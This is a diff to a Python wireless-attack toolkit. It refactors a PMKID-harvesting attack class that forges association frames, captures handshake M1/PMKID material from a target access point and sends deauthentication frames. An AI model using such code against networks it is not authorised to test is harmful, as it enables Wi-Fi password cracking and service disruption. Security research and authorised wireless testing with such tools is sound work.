@@ -37,6 +37,7 @@ from wifit3.dot11.pmf import PmfPosture
 from wifit3.dot11.rsn import AKM_PSK
 
 from .campaign import Campaign
+from wifit3.wlan.interface import WlanInterface
 from wifit3.wlan.station import Association
 
 logger = logging.getLogger(__name__)
@@ -141,11 +142,11 @@ class PmkidHarvestAttack(Campaign):
             return None
         return ap_state.handshakes.get(mac_to_str(self.source_mac))
 
-    async def _send_leaving_deauth(self, count: int = 3) -> None:
+    async def _send_leaving_deauth(self, iface: WlanInterface, count: int = 3) -> None:
         """Deauth the AP (×count) the instant we have M1 (we're done)."""
         frame = self._build_deauth()
         for _ in range(count):
-            await self.iface.send_no_wait(frame)
+            await iface.send_no_wait(frame)
             await asyncio.sleep(0.003)
 
     async def _loop(self) -> None:
@@ -177,8 +178,7 @@ class PmkidHarvestAttack(Campaign):
         logger.info("[PMKID] forged Assoc RSN IE (AKM→PSK 0x%02x, mfp_capable=%s): %s",
                     akm, self.target.pmf_capable, self._assoc_rsn_ie.hex())
 
-        lease = self.array.lease(channel=self.target.channel, fake_mac=True, bssid=self.bssid_bytes,
-                                 iface=self.iface)
+        lease = self.array.lease(channel=self.target.channel, fake_mac=True, bssid=self.bssid_bytes)
         async with lease as iface:
             self.source_mac = str_to_mac(lease.active_monitor_mac)
             for attempt in range(1, self.attempts + 1):
@@ -210,7 +210,7 @@ class PmkidHarvestAttack(Campaign):
                         return
                     hs = self._received_m1()
                     if hs is not None:
-                        await self._send_leaving_deauth()
+                        await self._send_leaving_deauth(iface)
                         await asyncio.sleep(0.5)
                         if hs.pmkid:
                             if hs.pmkid_akm is None:
